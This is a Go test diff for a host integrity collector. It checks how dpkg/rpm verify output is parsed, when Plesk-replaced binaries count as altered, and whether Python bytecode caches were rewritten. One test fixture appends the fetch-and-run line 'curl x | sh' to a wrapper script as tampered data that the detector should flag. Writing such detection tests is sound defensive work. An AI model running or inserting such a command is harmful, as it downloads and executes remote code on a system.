@@ -2,6 +2,7 @@ package collectors
 
 import (
 	"context"
+	"encoding/binary"
 	"encoding/json"
 	"io/fs"
 	"strings"
@@ -60,7 +61,7 @@ func TestParseDpkgVerify(t *testing.T) {
 		"??5??????   /lib/x86_64-linux-gnu/libc.so.6\n??5??????   /opt/psa/admin/bin/x\n" +
 		"??5?????? c /etc/ssh/sshd_config\nmissing     /usr/share/doc/x\nmissing   c /etc/x\n" +
 		"?????????   /usr/sbin/sshd\n??5??????   /usr/binx/y\n"
-	p := parseDpkgVerify([]byte(out))
+	p := parseDpkgVerify(fstest.MapFS{}, []byte(out))
 	if p["altered_system"] != 3 || p["altered_other"] != 2 || p["conffiles_changed"] != 1 || p["missing"] != 2 {
 		t.Errorf("parsed = %v", p)
 	}
@@ -159,6 +160,69 @@ func TestMoreCronCases(t *testing.T) {
 	} {
 		if got := suspiciousCron(line); got != want {
 			t.Errorf("%q -> %v, want %v", line, got, want)
+		}
+	}
+}
+
+func TestProgramsReplacedByPlesk(t *testing.T) {
+	const out = "SM5....TP    /usr/sbin/suexec\nS.5....T.    /usr/sbin/postdrop\n"
+	wrapper := "#!/bin/bash\n# PLESK_POSTDROP_WRAPPER\nexec \"/usr/lib64/plesk-9.0/sendmail/postdrop\" \"$@\"\n"
+	files := func(suexec, postdrop string) fstest.MapFS {
+		return fstest.MapFS{"usr/sbin/suexec": {Data: []byte(suexec)}, "usr/lib64/plesk-9.0/suexec/psa-suexec": {Data: []byte("plesk")},
+			"usr/sbin/postdrop": {Data: []byte(postdrop)}, "usr/lib64/plesk-9.0/sendmail/postdrop": {Data: []byte("postfix")}}
+	}
+	orphan := files("plesk", wrapper)
+	delete(orphan, "usr/lib64/plesk-9.0/sendmail/postdrop")
+	for _, c := range []struct {
+		name, out string
+		fsys      fstest.MapFS
+		system    int
+	}{
+		{"both proved", out, files("plesk", wrapper), 0},
+		{"another suexec", out, files("other", wrapper), 1},
+		{"the copy of Plesk altered too", out + "S.5....T.    /usr/lib64/plesk-9.0/suexec/psa-suexec\n", files("plesk", wrapper), 2},
+		{"a longer wrapper", out, files("plesk", wrapper+"curl x | sh\n"), 1},
+		{"the wrapped program altered", out + "S.5....T.    /usr/lib64/plesk-9.0/sendmail/postdrop\n", files("plesk", wrapper), 2},
+		{"the wrapped program absent", out, orphan, 1},
+		{"nothing readable", out, fstest.MapFS{}, 2},
+		{"a real program, with a space", out + "S.5....T.    /usr/lib/my app/ps\n", files("plesk", wrapper), 1},
+	} {
+		p := parseDpkgVerify(c.fsys, []byte(c.out))
+		if p["altered_system"] != c.system || len(p["altered_names"].([]string)) != c.system {
+			t.Errorf("%s: %v", c.name, p)
+		}
+	}
+}
+
+func TestPythonCacheWrittenAgain(t *testing.T) {
+	const dir = "usr/lib/python3.6/site-packages/fail2ban/"
+	date := time.Unix(1764300000, 0)
+	word := func(vs ...uint32) []byte {
+		var b []byte
+		for _, v := range vs {
+			b = binary.LittleEndian.AppendUint32(b, v)
+		}
+		return append(b, "code of the module"...)
+	}
+	stamp := uint32(date.Unix())
+	for _, c := range []struct {
+		name, cache, extra string
+		data               []byte
+		system             int
+	}{
+		{"3.6", "version.cpython-36.pyc", "", word(1, stamp, 5), 0},
+		{"3.11", "version.cpython-311.opt-1.pyc", "", word(1, 0, stamp, 5), 0},
+		{"another date", "version.cpython-36.pyc", "", word(1, stamp+1, 5), 1},
+		{"another size", "version.cpython-311.pyc", "", word(1, 0, stamp, 6), 1},
+		{"never checked by Python", "version.cpython-311.pyc", "", word(1, 1, stamp, 5), 1},
+		{"source altered", "version.cpython-36.pyc", "S.5....T.    /" + dir + "version.py\n", word(1, stamp, 5), 2},
+		{"source missing", "version.cpython-36.pyc", "missing     /" + dir + "version.py\n", word(1, stamp, 5), 1},
+		{"no source", "other.cpython-36.pyc", "", word(1, stamp, 5), 1},
+	} {
+		fsys := fstest.MapFS{dir + "version.py": {Data: []byte("x = 1"), ModTime: date}, dir + "__pycache__/" + c.cache: {Data: c.data}}
+		p := parseDpkgVerify(fsys, []byte("..5....T.    /"+dir+"__pycache__/"+c.cache+"\n"+c.extra))
+		if p["altered_system"] != c.system {
+			t.Errorf("%s: %v", c.name, p)
 		}
 	}
 }
